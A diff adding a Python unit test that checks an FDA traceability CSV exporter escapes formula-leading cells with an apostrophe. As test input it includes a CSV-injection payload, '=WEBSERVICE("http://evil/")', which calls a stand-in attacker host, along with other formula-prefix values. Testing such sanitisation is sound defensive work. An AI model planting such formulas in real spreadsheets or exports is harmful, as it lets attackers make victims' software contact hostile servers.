@@ -233,3 +233,27 @@ def test_fda_export_sanitizes_every_cell_before_csv_writing(
     assert row["TLC_Source_Reference"] == f"'{formula}"
     assert row["Immediate_Previous_Source"] == f"'{formula}"
     assert row["SHA256_Hash"] == f"'{formula}"
+
+def test_render_fda_csv_neutralizes_formula_prefixes_in_free_text() -> None:
+    """Free-text cells that start with a formula character are quoted with a
+    leading apostrophe; numeric and identifier cells are left as they are."""
+    row = {
+        "event_type": "shipping",
+        "traceability_lot_code": "LOT-1",
+        "product_description": '=WEBSERVICE("http://evil/")',
+        "quantity": 10,
+        "unit_of_measure": "cases",
+        "event_timestamp": datetime(2026, 3, 10, 12, 0, tzinfo=timezone.utc),
+        "ship_from": "@SUM(A1)",
+        "ship_to": "+1-555-0100",
+        "carrier": "-cmd",
+        "temperature_c": -18,
+        "sha256_hash": "abc",
+    }
+    parsed = next(csv.DictReader(epcis_export._render_fda_csv([row]).splitlines()))
+    assert parsed["Product_Description"] == '\'=WEBSERVICE("http://evil/")'
+    assert parsed["Ship_From_Location"] == "'@SUM(A1)"
+    assert parsed["Ship_To_Location"] == "'+1-555-0100"
+    assert parsed["Carrier"] == "'-cmd"
+    assert parsed["Quantity"] == "10"
+    assert parsed["Temperature_C"] == "-18"
